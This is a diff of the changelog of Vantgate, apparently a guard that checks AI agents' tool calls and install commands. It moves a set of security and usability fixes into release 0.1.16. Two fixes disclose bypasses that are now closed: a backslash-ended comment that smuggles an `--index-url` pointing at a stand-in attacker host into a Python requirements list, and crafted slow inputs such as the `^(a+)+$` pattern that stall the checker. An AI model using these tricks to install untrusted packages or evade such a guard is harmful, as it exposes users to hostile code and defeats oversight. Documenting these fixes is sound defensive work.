@@ -1,21 +1,5 @@
 # Changelog
 
-## Unreleased
-
-### Fixed
-
-- A list of Python packages is read as pip reads it. After a comment that ends with a backslash, or with a rare line end such as `U+2028`, pip takes the next line for a line of its own, and Vantgate did not: `# note \` followed by `--index-url https://evil.example/simple` installed from that address without a question. Up to 0.1.16 too.
-- Texts written to be slow no longer hold up the proxy or the hook. Some patterns read the same run again from each of its places: 20,000 blanks, line ends or letters without a space in a result, a command, a lock file, a `setup.cfg` or an error message took up to 20 seconds, and 100,000 took minutes. The time now grows with the length alone: about a second for the worst text of 100,000.
-- A check that still takes too long is stopped, also in the middle of one pattern, such as one from your own policy (`pattern: ^(a+)+$`). The proxy blocks that call or result after 10 seconds, tells the client, writes it to the audit log and goes on with the next one. The hook asks after 30 seconds. Before, neither could do anything until the pattern was done.
-- The Claude Code plugin no longer names a version that npm does not have yet. For about 3 minutes at the release of 0.1.15 an update gave a plugin that asked about every install command, and whose `/vantgate:setup` and `/vantgate:doctor` failed. The marketplace now takes the plugin from the branch `claude-plugin`, which the release moves last, after npm has the version.
-- `vantgate setup`, `doctor` and `audit --user` also read Claude Code's config when `CLAUDE_CONFIG_DIR` is set. Before, setup said that there was no config.
-- `/vantgate:doctor` says when the installed `vantgate` command, which your servers run behind, is older than the plugin. Updating the plugin does not update it. How to update, turn off and remove the plugin is in [USAGE.md](USAGE.md#claude-codes-own-bash-tool).
-- On a Node.js too old to run Vantgate (18, for example), `vantgate` says which version it needs. Before, it stopped with `SyntaxError: The requested module 'node:crypto' does not provide an export named 'hash'`.
-- Someone who has set nothing up yet is told what to do next: `vantgate setup` without any MCP server, and `doctor`, `learn` and a server start without a policy file (before: `ENOENT: no such file or directory`).
-- `--help` after a command (`vantgate ui --help`) shows the list of commands, and a mistyped command points to it.
-- README: what to do when `npm install -g` stops with `EACCES`, a server to try Vantgate with, and the exact request that shows the first block.
-- README: `npm audit signatures` ends with an error for a global install, so the way to check a release now starts with an install in an empty folder.
-
 ## 0.1.16 (beta, 2026-12-24)
 
 **What you may notice after the update.** Your policy, approved tools, logins and audit log keep working as they are. A shell script of more than 10,000 characters given as one command is asked about more often (16 of 35 public scripts instead of 7). `vantgate audit` marks four files of oh-my-zsh as holding a hidden command; they are harmless.
@@ -28,6 +12,20 @@
 
 ### Fixed
 
+- A list of Python packages is read as pip reads it. After a comment that ends with a backslash, or with a rare line end such as `U+2028`, pip takes the next line for a line of its own, and Vantgate did not: `# note \` followed by `--index-url https://evil.example/simple` installed from that address without a question. Up to 0.1.15 too.
+- Texts written to be slow no longer hold up the proxy or the hook. Some patterns read the same run again from each of its places: 20,000 blanks, line ends or letters without a space in a result, a command, a lock file, a `setup.cfg` or an error message took up to 20 seconds, and 100,000 took minutes. The time now grows with the length alone: about a second for the worst text of 100,000.
+- A check that still takes too long is stopped, also in the middle of one pattern, such as one from your own policy (`pattern: ^(a+)+$`). The proxy blocks that call or result after 10 seconds, tells the client, writes it to the audit log and goes on with the next one. The hook asks after 30 seconds. Before, neither could do anything until the pattern was done.
+- The Claude Code plugin no longer names a version that npm does not have yet. For about 3 minutes at the release of 0.1.15 an update gave a plugin that asked about every install command, and whose `/vantgate:setup` and `/vantgate:doctor` failed. The marketplace now takes the plugin from the branch `claude-plugin`, which the release moves last, after npm has the version.
+- `vantgate setup`, `doctor` and `audit --user` also read Claude Code's config when `CLAUDE_CONFIG_DIR` is set. Before, setup said that there was no config.
+- `/vantgate:doctor` says when the installed `vantgate` command, which your servers run behind, is older than the plugin. Updating the plugin does not update it. How to update, turn off and remove the plugin is in [USAGE.md](USAGE.md#claude-codes-own-bash-tool).
+- On a Node.js too old to run Vantgate (18, for example), `vantgate` says which version it needs. Before, it stopped with `SyntaxError: The requested module 'node:crypto' does not provide an export named 'hash'`.
+- Someone who has set nothing up yet is told what to do next: `vantgate setup` without any MCP server, and `doctor`, `learn` and a server start without a policy file (before: `ENOENT: no such file or directory`).
+- `--help` after a command (`vantgate ui --help`) shows the list of commands, and a mistyped command points to it.
+- README: what to do when `npm install -g` stops with `EACCES`, a server to try Vantgate with, and the exact request that shows the first block.
+- **Approval page.** The reason a call is asked about is shown in the page's language, not only in English. When the call was already answered, timed out or its server ended, the page says so and its buttons are off; before, a click did nothing.
+- **Settings page.** Switching something with the keyboard keeps the focus on that switch. Screen readers get a short name for each switch and the headings of the tool table, borders of fields have enough contrast, and nothing is wider than a 320 pixel screen.
+- Chinese text uses Chinese punctuation, and the lists of tool names in translated views have no English words in them.
+- README: `npm audit signatures` ends with an error for a global install, so the way to check a release now starts with an install in an empty folder.
 - `vantgate setup --undo` turned a server whose own argument is `--url` into a remote server when the kept copy of the config was gone.
 - `vantgate learn` left out a tool you had been asked about and allowed, so it was blocked once learning mode ended.
 - `vantgate activity` left out calls you allowed when asked and counted a call with a warning twice.
